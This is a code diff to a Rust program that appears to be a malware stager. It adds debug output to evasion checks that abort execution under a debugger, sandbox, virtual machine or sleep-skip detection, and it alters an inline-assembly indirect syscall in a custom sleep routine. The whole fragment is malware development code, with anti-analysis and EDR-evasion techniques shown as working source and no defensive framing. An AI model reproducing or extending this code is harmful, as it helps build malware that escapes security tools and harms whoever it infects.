@@ -52,15 +52,23 @@ impl Default for SYSTEM_INFO {
 
 pub fn preflight_checks() -> bool {
     if is_debugged() {
+        #[cfg(stager_debug)]
+        println!("[DEBUG] Evasion check failed: is_debugged");
         return false;
     }
     if is_sandbox() {
+        #[cfg(stager_debug)]
+        println!("[DEBUG] Evasion check failed: is_sandbox");
         return false;
     }
     if is_vm() {
+        #[cfg(stager_debug)]
+        println!("[DEBUG] Evasion check failed: is_vm");
         return false;
     }
     if sleep_skip_detected() {
+        #[cfg(stager_debug)]
+        println!("[DEBUG] Evasion check failed: sleep_skip_detected");
         return false;
     }
     true
@@ -327,7 +335,7 @@ pub fn custom_sleep(millis: u64) {
                     // Indirect Syscall
                     std::arch::asm!(
                         "mov r10, rcx",
-                        "jmp {}",
+                        "call {}",
                         in(reg) gadget_addr,
                         in("rcx") 0usize, // Alertable = FALSE
                         in("rdx") &interval as *const i64,
